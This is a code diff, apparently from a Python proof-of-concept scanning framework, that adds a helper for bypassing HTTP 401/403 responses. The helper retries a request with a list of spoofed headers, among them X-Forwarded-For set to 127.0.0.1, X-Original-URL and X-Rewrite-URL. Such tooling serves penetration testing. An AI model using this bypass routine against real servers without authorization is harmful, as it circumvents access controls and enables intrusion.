@@ -148,3 +148,52 @@ class BasePOC(ABC):
             return ept(path, max_variants=max_variants)
         except Exception:
             return []
+
+    # ================================================================
+    # 40x 绕过辅助
+    # ================================================================
+
+    # IP/Host/URL 伪造 Header 列表
+    _BYPASS_40X_HEADERS = [
+        {"X-Forwarded-For": "127.0.0.1"},
+        {"X-Forwarded-For": "10.0.0.1"},
+        {"X-Real-IP": "127.0.0.1"},
+        {"X-Client-IP": "127.0.0.1"},
+        {"True-Client-IP": "127.0.0.1"},
+        {"X-Forwarded-Host": "localhost"},
+        {"X-Host": "localhost"},
+        {"X-Original-URL": None},   # None = 用当前请求路径
+        {"X-Rewrite-URL": None},
+    ]
+
+    async def bypass_40x(self, url: str, method: str = "GET", **req_kwargs) -> Optional[Dict[str, Any]]:
+        """当请求返回 403/401 时，尝试多种 Header 伪造绕过
+
+        返回成功绕过后的响应 dict，若全部失败返回 None。
+
+        用法:
+            resp = await self.http.get(url)
+            if resp and resp["status"] == 403:
+                resp = await self.bypass_40x(url)
+                if resp and resp["status"] == 200:
+                    # 绕过成功
+        """
+        from urllib.parse import urlparse
+        parsed = urlparse(url)
+        current_path = parsed.path
+
+        for headers in self._BYPASS_40X_HEADERS:
+            # 处理 X-Original-URL / X-Rewrite-URL（值为 None 时用当前路径）
+            final_headers = {}
+            for k, v in headers.items():
+                if v is None:
+                    final_headers[k] = current_path
+                else:
+                    final_headers[k] = v
+
+            resp = await self.http.request(
+                method, url, headers=final_headers, use_cache=False, **req_kwargs,
+            )
+            if resp and resp.get("status", 0) not in (401, 403, 404):
+                return resp
+        return None
